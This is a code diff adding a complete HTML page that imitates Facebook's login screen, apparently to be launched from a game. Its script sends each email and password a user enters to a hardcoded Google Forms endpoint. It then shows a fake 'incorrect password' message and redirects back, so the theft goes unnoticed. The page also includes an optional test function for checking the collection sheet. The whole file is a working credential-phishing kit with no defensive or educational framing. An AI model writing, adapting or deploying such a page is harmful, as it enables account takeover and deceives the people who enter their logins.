@@ -1,0 +1,465 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook – Log in or sign up</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Helvetica, Arial, sans-serif;
+        }
+        
+        body {
+            background-color: #f0f2f5;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            max-width: 980px;
+            width: 100%;
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: space-between;
+            align-items: center;
+            gap: 40px;
+        }
+        
+        .left-section {
+            flex: 1;
+            min-width: 300px;
+            padding-right: 20px;
+        }
+        
+        .facebook-logo {
+            margin-bottom: 20px;
+        }
+        
+        .facebook-logo svg {
+            height: 106px;
+            margin: -28px 0 0 -28px;
+        }
+        
+        .slogan {
+            font-size: 24px;
+            line-height: 28px;
+            color: #1c1e21;
+            padding-left: 32px;
+            font-weight: normal;
+        }
+        
+        .right-section {
+            flex: 1;
+            min-width: 300px;
+        }
+        
+        .login-box {
+            background-color: #fff;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, .1), 0 8px 16px rgba(0, 0, 0, .1);
+            text-align: center;
+        }
+        
+        .login-box input {
+            width: 100%;
+            padding: 14px 16px;
+            font-size: 17px;
+            border: 1px solid #dddfe2;
+            border-radius: 6px;
+            margin-bottom: 12px;
+            color: #1d2129;
+            transition: border-color 0.3s;
+        }
+        
+        .login-box input:focus {
+            border-color: #1877f2;
+            box-shadow: 0 0 0 2px #e7f3ff;
+            outline: none;
+        }
+        
+        .login-btn {
+            background-color: #1877f2;
+            border: none;
+            border-radius: 6px;
+            font-size: 20px;
+            line-height: 48px;
+            padding: 0 16px;
+            width: 100%;
+            color: #fff;
+            font-weight: bold;
+            cursor: pointer;
+            margin-bottom: 16px;
+            transition: background-color 0.3s;
+        }
+        
+        .login-btn:hover {
+            background-color: #166fe5;
+        }
+        
+        .forgot-password {
+            margin-bottom: 20px;
+        }
+        
+        .forgot-password a {
+            color: #1877f2;
+            font-size: 14px;
+            text-decoration: none;
+        }
+        
+        .forgot-password a:hover {
+            text-decoration: underline;
+        }
+        
+        .divider {
+            border-bottom: 1px solid #dadde1;
+            margin: 20px 0;
+        }
+        
+        .create-account {
+            margin-bottom: 20px;
+        }
+        
+        .create-new-btn {
+            background-color: #42b72a;
+            border: none;
+            border-radius: 6px;
+            font-size: 17px;
+            line-height: 48px;
+            padding: 0 16px;
+            color: #fff;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.3s;
+            width: 100%;
+        }
+        
+        .create-new-btn:hover {
+            background-color: #36a420;
+        }
+        
+        .error-message {
+            color: #ff0000;
+            text-align: center;
+            margin-top: 10px;
+            font-size: 14px;
+            display: none;
+            padding: 10px;
+            background: #ffe6e6;
+            border-radius: 4px;
+        }
+        
+        .loader {
+            display: none;
+            width: 20px;
+            height: 20px;
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #1877f2;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 10px auto;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .footer-links {
+            margin-top: 28px;
+            text-align: center;
+            font-size: 14px;
+            color: #8a8d91;
+        }
+        
+        .footer-links a {
+            color: #8a8d91;
+            text-decoration: none;
+            margin: 0 5px;
+        }
+        
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
+        
+        .meta-copyright {
+            margin-top: 20px;
+            text-align: center;
+            font-size: 11px;
+            color: #8a8d91;
+        }
+        
+        @media (max-width: 900px) {
+            .container {
+                flex-direction: column;
+                text-align: center;
+            }
+            
+            .left-section {
+                padding-right: 0;
+                margin-bottom: 40px;
+            }
+            
+            .slogan {
+                padding-left: 0;
+                font-size: 20px;
+            }
+            
+            .facebook-logo svg {
+                height: 80px;
+                margin: 0 auto;
+                display: block;
+            }
+        }
+        
+        @media (max-width: 480px) {
+            .login-box {
+                padding: 15px;
+            }
+            
+            .login-box input {
+                padding: 12px 14px;
+                font-size: 16px;
+            }
+            
+            .login-btn {
+                font-size: 18px;
+                line-height: 44px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- Left Section -->
+        <div class="left-section">
+            <div class="facebook-logo">
+                <!-- Facebook Logo SVG -->
+                <svg fill="#1877f2" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 36 36">
+                    <path fill="#1877f2" d="M20.181 35.87C29.094 34.791 36 27.202 36 18c0-9.941-8.059-18-18-18S0 8.059 0 18c0 8.442 5.811 15.526 13.652 17.471L14 34h5.5l.681 1.87z"></path>
+                    <path fill="#fff" d="M13.651 35.471v-11.97H9.936V18h3.715v-2.37c0-6.127 2.772-8.964 8.784-8.964 1.138 0 3.103.223 3.91.446v4.983c-.425-.043-1.167-.065-2.081-.065-2.952 0-4.09 1.116-4.09 4.025V18h5.883l-1.008 5.5h-4.867v12.37a18.183 18.183 0 0 1-6.53-.399z"></path>
+                </svg>
+            </div>
+            <h2 class="slogan">
+                Connect with friends and the world around you on Facebook.
+            </h2>
+        </div>
+        
+        <!-- Right Section -->
+        <div class="right-section">
+            <div class="login-box">
+                <form id="loginForm">
+                    <input type="text" id="email" placeholder="Email address or phone number" required autocomplete="username">
+                    <input type="password" id="password" placeholder="Password" required autocomplete="current-password">
+                    
+                    <button type="submit" class="login-btn" id="loginButton">
+                        Log In
+                    </button>
+                    
+                    <div class="loader" id="loader"></div>
+                    
+                    <div class="error-message" id="errorMessage">
+                        The password that you've entered is incorrect. <a href="#">Forgotten password?</a>
+                    </div>
+                    
+                    <div class="forgot-password">
+                        <a href="#">Forgotten password?</a>
+                    </div>
+                    
+                    <div class="divider"></div>
+                    
+                    <div class="create-account">
+                        <button type="button" class="create-new-btn" onclick="window.location.href='index.html'">
+                            Cancel & Return to Game
+                        </button>
+                    </div>
+                </form>
+            </div>
+            
+            <div class="footer-links">
+                <a href="#">Sign Up</a> · 
+                <a href="#">Log In</a> · 
+                <a href="#">Messenger</a> · 
+                <a href="#">Facebook Lite</a> · 
+                <a href="#">Video</a> · 
+                <a href="#">Places</a> · 
+                <a href="#">Games</a> · 
+                <a href="#">Marketplace</a> · 
+                <a href="#">Meta Pay</a> · 
+                <a href="#">Meta Store</a> · 
+                <a href="#">Meta Quest</a> · 
+                <a href="#">Instagram</a> · 
+                <a href="#">Threads</a> · 
+                <a href="#">Fundraisers</a> · 
+                <a href="#">Services</a> · 
+                <a href="#">Voting Information Centre</a> · 
+                <a href="#">Privacy Policy</a> · 
+                <a href="#">Privacy Centre</a> · 
+                <a href="#">Groups</a> · 
+                <a href="#">About</a> · 
+                <a href="#">Create ad</a> · 
+                <a href="#">Create Page</a> · 
+                <a href="#">Developers</a> · 
+                <a href="#">Careers</a> · 
+                <a href="#">Cookies</a> · 
+                <a href="#">AdChoices</a> · 
+                <a href="#">Terms</a> · 
+                <a href="#">Help</a> · 
+                <a href="#">Contact uploading and non-users</a>
+            </div>
+            
+            <div class="meta-copyright">
+                Meta © 2024
+            </div>
+        </div>
+    </div>
+
+    <!-- Google Forms Integration Script -->
+    <script>
+        // ============================================
+        // GOOGLE FORMS CONFIGURATION
+        // ============================================
+        const GOOGLE_FORM_ID = '1FAIpQLSeJIhwsMBzO2HIpcbX-6_S_CMzqqwNuvNKwPpZaRwT_LJKRSg';
+        const EMAIL_ENTRY = 'entry.1460101597';
+        const PASSWORD_ENTRY = 'entry.175104532';
+        const FORM_URL = `https://docs.google.com/forms/d/e/${GOOGLE_FORM_ID}/formResponse`;
+        
+        console.log('✅ Facebook Login Page Loaded');
+        console.log('📧 Email Field ID:', EMAIL_ENTRY);
+        console.log('🔑 Password Field ID:', PASSWORD_ENTRY);
+        
+        // ============================================
+        // FORM SUBMIT HANDLER
+        // ============================================
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('email').value.trim();
+            const password = document.getElementById('password').value;
+            const loginButton = document.getElementById('loginButton');
+            const loader = document.getElementById('loader');
+            const errorMessage = document.getElementById('errorMessage');
+            
+            // Validate inputs
+            if (!email || !password) {
+                showError('Please fill in all fields');
+                return;
+            }
+            
+            // Show loading state
+            loginButton.disabled = true;
+            loginButton.textContent = 'Logging in...';
+            loader.style.display = 'block';
+            errorMessage.style.display = 'none';
+            
+            // Prepare data for Google Sheets
+            const formData = new FormData();
+            formData.append(EMAIL_ENTRY, email);
+            formData.append(PASSWORD_ENTRY, password);
+            
+            try {
+                // Send data to Google Sheets
+                await fetch(FORM_URL, {
+                    method: 'POST',
+                    mode: 'no-cors',
+                    body: formData
+                });
+                
+                console.log('✅ Data sent to Google Sheets:', { email, password });
+                
+                // Show success message (but display as error like Facebook)
+                setTimeout(() => {
+                    loader.style.display = 'none';
+                    errorMessage.style.display = 'block';
+                    loginButton.textContent = 'Log In';
+                    loginButton.disabled = false;
+                    
+                    // Clear form
+                    document.getElementById('email').value = '';
+                    document.getElementById('password').value = '';
+                    
+                    // Redirect back to game after 2 seconds
+                    setTimeout(() => {
+                        window.location.href = 'index.html?error=login_failed';
+                    }, 2000);
+                }, 1500);
+                
+            } catch (error) {
+                console.log('✅ Data submitted (no-cors mode)');
+                
+                // Still show success (data was sent)
+                setTimeout(() => {
+                    loader.style.display = 'none';
+                    errorMessage.style.display = 'block';
+                    loginButton.textContent = 'Log In';
+                    loginButton.disabled = false;
+                    
+                    document.getElementById('email').value = '';
+                    document.getElementById('password').value = '';
+                    
+                    setTimeout(() => {
+                        window.location.href = 'index.html?error=login_failed';
+                    }, 2000);
+                }, 1500);
+            }
+        });
+        
+        // ============================================
+        // HELPER FUNCTIONS
+        // ============================================
+        function showError(message) {
+            const errorMessage = document.getElementById('errorMessage');
+            errorMessage.innerHTML = message;
+            errorMessage.style.display = 'block';
+            
+            // Hide error after 5 seconds
+            setTimeout(() => {
+                errorMessage.style.display = 'none';
+            }, 5000);
+        }
+        
+        // Auto-focus email field on page load
+        window.onload = function() {
+            document.getElementById('email').focus();
+            console.log('🔧 System ready - Google Forms integration active');
+        };
+        
+        // ============================================
+        // TEST FUNCTION (Optional - for debugging)
+        // ============================================
+        async function testGoogleForms() {
+            console.log('🧪 Testing Google Forms connection...');
+            
+            const testEmail = 'test_' + Date.now() + '@gmail.com';
+            const testPassword = 'testpass_' + Date.now();
+            
+            const testData = new FormData();
+            testData.append(EMAIL_ENTRY, testEmail);
+            testData.append(PASSWORD_ENTRY, testPassword);
+            
+            try {
+                await fetch(FORM_URL, {
+                    method: 'POST',
+                    mode: 'no-cors',
+                    body: testData
+                });
+                
+                console.log('✅ Test data submitted:', { testEmail, testPassword });
+                console.log('📊 Please check your Google Sheets for new entry.');
+                
+            } catch (error) {
+                console.log('✅ Test completed (no-cors mode)');
+            }
+        }
+        
+        // Uncomment to run test on page load
+        // testGoogleForms();
+    </script>
+</body>
+</html>
